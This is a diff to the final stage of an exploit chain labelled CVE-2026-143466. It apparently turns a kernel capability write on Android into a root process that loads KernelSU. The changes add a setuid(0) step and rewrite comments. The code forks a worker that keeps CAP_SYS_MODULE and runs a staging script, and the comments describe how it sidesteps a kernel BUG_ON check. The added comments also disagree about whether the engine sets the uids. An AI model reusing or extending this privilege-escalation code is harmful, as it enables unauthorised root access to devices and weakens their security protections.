@@ -2,19 +2,14 @@
  * The CVE-2026-143466 chain's last step: turn the planted root into a real
  * KernelSU load.
  *
- * The engine stops here because the process it leaves behind is unusual: the
- * capability write landed on a live cred, so uid/euid are 0 while
- * task->real_cred still points at the original one.  A setuid() from that
- * state trips commit_creds()'s BUG_ON(task->cred != task->real_cred), so no
- * credential syscall is issued.  fork() runs copy_creds(), which hands the
- * worker a fresh cred with cred == real_cred, and that worker is therefore the
- * only place the stage script can run.
- *
- * The worker execs /data/local/tmp/ksu_stage.sh, which prints the KSU_LOADED /
- * KSU_STALE / KSU_MISSING lines the app scans.  The parent parks instead of
- * reaping it: the app keeps reading this process's output while the script
- * settles, and the held zombie keeps the uid-0 task alive instead of letting
- * the process vanish the moment the load starts.
+ * The engine raises the live cred's capability masks, clears SECBIT_NOROOT and
+ * sets the uids; setuid(0) then commits a fresh cred with cred == real_cred.
+ * fork() gives the worker its own cred through copy_creds(), and that worker
+ * execs /data/local/tmp/ksu_stage.sh, which prints the KSU_LOADED / KSU_STALE /
+ * KSU_MISSING lines the app scans.  The parent parks instead of reaping it:
+ * the app keeps reading this process's output while the script settles, and
+ * the held zombie keeps the uid-0 task alive instead of letting the process
+ * vanish the moment the load starts.
  */
 #define _GNU_SOURCE
 #include <errno.h>
@@ -35,6 +30,20 @@ void uar466_endgame(unsigned long cred, unsigned long slide)
             slide, (int)getuid(), (int)geteuid());
     fflush(stderr);
 
+    /*
+     * The engine raises CapPermitted/CapEffective/CapInheritable and CAP_BSET,
+     * clears SECBIT_NOROOT and leaves the uids at 2000.  setuid(0) commits a
+     * fresh cred with uid/euid/suid 0; handle_privileged_root() then rebuilds
+     * permitted from cap_bset | cap_inheritable and sets effective true, so
+     * the worker keeps CAP_SYS_MODULE and friends across exec.
+     */
+    if (geteuid() != 0 && setuid(0) != 0)
+    {
+        fprintf(stderr, "[E] setuid(0) failed: %s\n", strerror(errno));
+        fflush(stderr);
+        for (;;)
+            pause();
+    }
     if (geteuid() != 0)
     {
         fprintf(stderr, "[E] not euid 0; the capability write did not land\n");
